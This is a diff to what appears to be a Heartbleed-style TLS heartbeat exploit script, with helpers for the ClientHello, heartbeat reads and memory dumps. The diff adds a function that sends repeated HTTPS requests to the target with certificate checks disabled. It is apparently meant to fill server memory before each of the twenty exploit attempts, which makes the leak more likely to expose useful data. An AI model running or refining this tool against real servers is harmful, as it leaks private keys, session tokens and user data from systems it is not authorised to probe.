@@ -203,6 +203,12 @@ def send_heartbeat_and_read(sock: socket.socket, tls_version: int, dump_path: Op
 
         # Ignore other record types and continue reading
 
+import requests
+def warm_https_requests(host, port=8443):
+    requests.get(f"https://{host}:{port}/warm",
+                 headers={"Connection":"close"},
+                 verify=False, timeout=4.0)
+
 
 # ---------------------------------------------------------------------------
 # CLI
@@ -220,6 +226,7 @@ def main() -> int:
     print(f"[*] Connecting to {addr[0]}:{addr[1]} …")
 
     for i in range(20):
+        warm_https_requests(args.host, args.port)
         with socket.create_connection(addr, timeout=args.timeout) as s:
             send_client_hello(s)
             ver = wait_for_server_hello_done(s)
